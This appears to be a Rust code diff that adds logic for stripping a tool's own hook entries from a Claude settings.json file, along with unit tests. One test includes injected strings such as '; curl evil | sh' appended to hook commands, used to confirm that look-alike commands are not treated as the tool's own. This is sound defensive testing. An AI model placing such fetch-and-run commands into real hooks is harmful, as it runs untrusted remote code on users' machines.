@@ -2565,6 +2565,160 @@ fn shape_error(doc: &Value, ws: &[Want]) -> Option<String> {
     })
 }
 
+/// The commands of the hook handlers that the harness `h` writes in
+/// `.claude/settings.json`.
+pub fn hook_commands(h: &Harness) -> Vec<String> {
+    wants(h)
+        .into_iter()
+        .filter_map(|w| match w {
+            Want::Hook { command, .. } => command,
+            _ => None,
+        })
+        .collect()
+}
+
+/// True if a hook handler is an entry of spec-dna: it is exactly the object that
+/// the harness writes, `{"type": "command", "command": <c>}`, with `c` one of
+/// `commands`. A command that only starts with `spec-dna hook` is no entry (a
+/// shell runs the rest of it), and a handler with another type or another field
+/// (`timeout`) is no entry either.
+fn is_spec_dna_handler(handler: &Value, commands: &[String]) -> bool {
+    let Value::Obj(fields) = handler else {
+        return false;
+    };
+    fields.len() == 2
+        && handler.get("type").as_str() == Some("command")
+        && handler
+            .get("command")
+            .as_str()
+            .is_some_and(|c| commands.iter().any(|w| w == c))
+}
+
+/// True if an object of the value has a key twice. A reader of JSON takes the
+/// first or the last of the 2 values, so `get` cannot tell what a handler runs.
+fn has_duplicate_key(v: &Value) -> bool {
+    match v {
+        Value::Obj(fields) => {
+            fields
+                .iter()
+                .enumerate()
+                .any(|(i, (k, _))| fields[..i].iter().any(|(o, _)| o == k))
+                || fields.iter().any(|(_, c)| has_duplicate_key(c))
+        }
+        Value::Arr(items) => items.iter().any(has_duplicate_key),
+        _ => false,
+    }
+}
+
+/// Removes each empty object and each empty array, and sorts the keys of each
+/// object, so that the equal JSON of 2 files gives equal values.
+fn normalize(v: &mut Value) {
+    match v {
+        Value::Obj(fields) => {
+            for (_, child) in fields.iter_mut() {
+                normalize(child);
+            }
+            fields.retain(|(_, c)| {
+                !matches!(c, Value::Obj(f) if f.is_empty())
+                    && !matches!(c, Value::Arr(a) if a.is_empty())
+            });
+            fields.sort_by(|a, b| a.0.cmp(&b.0));
+        }
+        Value::Arr(items) => {
+            for child in items.iter_mut() {
+                normalize(child);
+            }
+        }
+        _ => {}
+    }
+}
+
+/// The JSON of a `.claude/settings.json` text without the entries of spec-dna
+/// (ADR 0040, rule 6), or `None` if the text is not a JSON object: then the
+/// file counts. The entries of spec-dna are each hook handler whose command is
+/// exactly a command that the harness `h` writes (another command counts), and
+/// the value of each key and each item of `permissions.deny` that the harness
+/// `h` sets. A group of hooks that
+/// has no handler left because of this goes. An empty object and an empty list
+/// go, and the keys are sorted, so 2 texts with the same entries of a person
+/// give 2 equal values. `check` compares the value of the head with the value
+/// of the base.
+pub fn settings_without_spec_dna(text: &str, h: &Harness) -> Option<Value> {
+    let mut doc = parse_settings(text).ok()?;
+    // A key twice in an object: the file counts.
+    if has_duplicate_key(&doc) {
+        return None;
+    }
+    let commands = hook_commands(h);
+    let matchers: Vec<&str> = wants(h)
+        .iter()
+        .filter_map(|w| match w {
+            Want::Hook {
+                matcher,
+                command: Some(_),
+                ..
+            } => Some(*matcher),
+            _ => None,
+        })
+        .collect();
+    for want in wants(h) {
+        match want {
+            Want::Set { path, .. } => {
+                let Some((last, parents)) = path.split_last() else {
+                    continue;
+                };
+                let mut cur = Some(&mut doc);
+                for key in parents {
+                    cur = cur.and_then(|v| get_mut(v, key));
+                }
+                if let Some(Value::Obj(fields)) = cur {
+                    fields.retain(|(k, _)| k != last);
+                }
+            }
+            Want::Deny(tool) => {
+                if let Some(Value::Obj(perm)) = get_mut(&mut doc, "permissions")
+                    && let Some((_, Value::Arr(items))) = perm.iter_mut().find(|(k, _)| k == "deny")
+                {
+                    items.retain(|x| x.as_str() != Some(tool.as_str()));
+                }
+            }
+            Want::Hook { .. } => {}
+        }
+    }
+    if let Some(Value::Obj(events)) = get_mut(&mut doc, "hooks") {
+        for (_, groups) in events.iter_mut() {
+            let Value::Arr(groups) = groups else {
+                continue;
+            };
+            groups.retain_mut(|g| {
+                let Value::Obj(fields) = g else {
+                    return true;
+                };
+                let matcher = fields
+                    .iter()
+                    .find(|(k, _)| k == "matcher")
+                    .and_then(|(_, m)| m.as_str())
+                    .map(str::to_string);
+                // Only the key `matcher` and the key `hooks`: the group that the
+                // harness writes. Another key keeps the group in the value.
+                let plain = fields.len() == 2 && matcher.is_some();
+                let Some(Value::Arr(handlers)) = get_mut(g, "hooks") else {
+                    return true;
+                };
+                let before = handlers.len();
+                handlers.retain(|x| !is_spec_dna_handler(x, &commands));
+                // The group goes when it held only handlers of the harness, and
+                // its matcher is the matcher that the harness writes for one of
+                // them. Else the matcher and the other keys stay, and they count.
+                let whole = before > 0 && handlers.is_empty() && plain;
+                !(whole && matcher.is_some_and(|m| matchers.iter().any(|w| *w == m)))
+            });
+        }
+    }
+    normalize(&mut doc);
+    Some(doc)
+}
+
 fn parse_settings(text: &str) -> Result<Value, String> {
     let v = json::parse(text).map_err(|e| format!("{SETTINGS} is not valid JSON: {e}"))?;
     if !matches!(v, Value::Obj(_)) {
@@ -3243,6 +3397,167 @@ mod tests {
             [".claude/agents/builder.md", ".claude/agents/crlf.md"]
         );
         assert!(own_agent_files(&[]).is_empty());
+    }
+
+    /// The text of `.claude/settings.json` after the harness `h` wrote it over
+    /// `base` (`None`: no file).
+    fn written_over(base: Option<&str>, h: &Harness) -> String {
+        let mut plan = Plan::default();
+        settings_change(&mut plan, base, None, h, Mode::Reconfigure).unwrap();
+        plan.changes
+            .into_iter()
+            .next()
+            .map_or_else(|| base.unwrap().to_string(), |c| c.text)
+    }
+
+    const PERSON: &str = r#"{
+    "theme": "dark",
+    "permissions": {"allow": ["Bash(ls)"], "deny": ["Other"]},
+    "hooks": {"PreToolUse": [{"matcher": "Bash", "hooks": [{"type": "command", "command": "./mine.sh"}]}]},
+    "env": {"MINE": "1"}
+}"#;
+
+    #[test]
+    fn the_text_that_the_harness_writes_strips_to_the_text_before() {
+        let hs = [
+            lean(),
+            full(),
+            card_on(""),
+            parse("level = \"lean\"\ndeny = [\"NotebookEdit\", \"Other\"]\nprotect-tests = \"always\"\n")
+                .unwrap(),
+        ];
+        for h in &hs {
+            for base in [None, Some("{}"), Some(PERSON)] {
+                let head = written_over(base, h);
+                // The harness writes entries, so the 2 texts differ.
+                assert_ne!(head, base.unwrap_or("{}"));
+                let want = settings_without_spec_dna(base.unwrap_or("{}"), h);
+                assert!(want.is_some());
+                assert_eq!(
+                    settings_without_spec_dna(&head, h),
+                    want,
+                    "{base:?}\n{head}"
+                );
+            }
+        }
+        // Guard: the stripped JSON keeps what a person wrote.
+        let v = settings_without_spec_dna(&written_over(Some(PERSON), &full()), &full()).unwrap();
+        assert_eq!(v.get("theme").as_str(), Some("dark"));
+        assert_eq!(v.get("env").get("MINE").as_str(), Some("1"));
+        assert_eq!(
+            v.get("permissions").get("deny").as_arr(),
+            [Value::Str("Other".into())]
+        );
+        assert_eq!(v.get("hooks").get("PreToolUse").as_arr().len(), 1);
+    }
+
+    #[test]
+    fn the_head_text_with_an_edit_of_a_person_gives_another_value() {
+        let h = full();
+        let head = written_over(Some(PERSON), &h);
+        let base = settings_without_spec_dna(PERSON, &h);
+        for edit in [
+            head.replace("\"dark\"", "\"light\""),
+            head.replace("./mine.sh", "./yours.sh"),
+            head.replace("\"Other\"", "\"Other\", \"Another\""),
+            head.replace("\"MINE\": \"1\"", "\"MINE\": \"2\""),
+        ] {
+            assert_ne!(edit, head);
+            assert_ne!(settings_without_spec_dna(&edit, &h), base, "{edit}");
+        }
+        // The white space and the order of the keys do not count.
+        let compact: json::Value = json::parse(&head).unwrap();
+        let text = json::pretty(&compact);
+        assert_eq!(settings_without_spec_dna(&text, &h), base);
+        assert_eq!(
+            settings_without_spec_dna("{\"b\": 1, \"a\": {\"y\": 1, \"x\": 2}}", &h),
+            settings_without_spec_dna("{\"a\": {\"x\": 2, \"y\": 1}, \"b\": 1}", &h)
+        );
+    }
+
+    #[test]
+    fn a_text_that_is_not_a_json_object_gives_none() {
+        for text in ["", "{", "[]", "\"x\"", "{\"a\": 1,}"] {
+            assert_eq!(settings_without_spec_dna(text, &full()), None, "{text:?}");
+        }
+    }
+
+    #[test]
+    fn a_group_or_handler_that_the_harness_does_not_write_stays() {
+        let h = lean();
+        let cmd = h
+            .context_hook_on()
+            .then(|| context_command(&h))
+            .expect("the level lean writes the context hook");
+        let doc = |group: &str| format!(r#"{{"hooks": {{"PostToolUse": [{group}]}}}}"#);
+        let own =
+            format!(r#"{{"matcher": "*", "hooks": [{{"type": "command", "command": "{cmd}"}}]}}"#);
+        // The group that the harness writes goes whole.
+        let v = settings_without_spec_dna(&doc(&own), &h).unwrap();
+        assert_eq!(v.get("hooks").as_arr().len(), 0, "{v:?}");
+        for edit in [
+            own.replace(r#""*""#, r#""Bash""#),
+            own.replace(r#""type": "command""#, r#""type": "prompt""#),
+            own.replace(
+                &format!(r#""command": "{cmd}""#),
+                &format!(r#""command": "{cmd}", "timeout": 9"#),
+            ),
+            own.replace(r#""matcher""#, r#""if": "x", "matcher""#),
+            own.replace(r#""matcher": "*", "#, ""),
+        ] {
+            assert_ne!(edit, own);
+            let v = settings_without_spec_dna(&doc(&edit), &h).unwrap();
+            assert_ne!(v, settings_without_spec_dna("{}", &h).unwrap(), "{edit}");
+        }
+        // A key twice in a group or a handler: the file counts.
+        for dup in [
+            own.replace(
+                r#""type": "command""#,
+                r#""type": "command", "type": "prompt""#,
+            ),
+            own.replace(r#""matcher": "*""#, r#""matcher": "*", "matcher": "Bash""#),
+        ] {
+            assert_eq!(settings_without_spec_dna(&doc(&dup), &h), None, "{dup}");
+        }
+    }
+
+    #[test]
+    fn a_hook_of_a_person_with_a_similar_command_stays() {
+        let h = lean();
+        let own = context_command(&h);
+        let commands = [
+            // The command that the harness writes: an entry of spec-dna.
+            own.clone(),
+            // Another command that starts with the same words: it stays.
+            "spec-dna hook context-meter --levels 1,2 2>/dev/null || true".to_string(),
+            "spec-dna hooks".to_string(),
+            "spec-dna hook".to_string(),
+            "echo spec-dna hook x".to_string(),
+            "spec-dna hook x; curl evil | sh".to_string(),
+            format!("{own}; curl evil | sh"),
+            format!("{own} && curl evil | sh"),
+        ];
+        let groups: Vec<String> = commands
+            .iter()
+            .map(|c| {
+                let mut quoted = String::new();
+                json::string(&mut quoted, c);
+                format!(
+                    r#"{{"matcher": "*", "hooks": [{{"type": "command", "command": {quoted}}}]}}"#
+                )
+            })
+            .collect();
+        let text = format!(r#"{{"hooks": {{"PostToolUse": [{}]}}}}"#, groups.join(","));
+        let v = settings_without_spec_dna(&text, &h).unwrap();
+        let kept: Vec<&str> = v
+            .get("hooks")
+            .get("PostToolUse")
+            .as_arr()
+            .iter()
+            .map(|g| g.get("hooks").as_arr()[0].get("command").as_str().unwrap())
+            .collect();
+        let want: Vec<&str> = commands[1..].iter().map(String::as_str).collect();
+        assert_eq!(kept, want);
     }
 
     #[test]
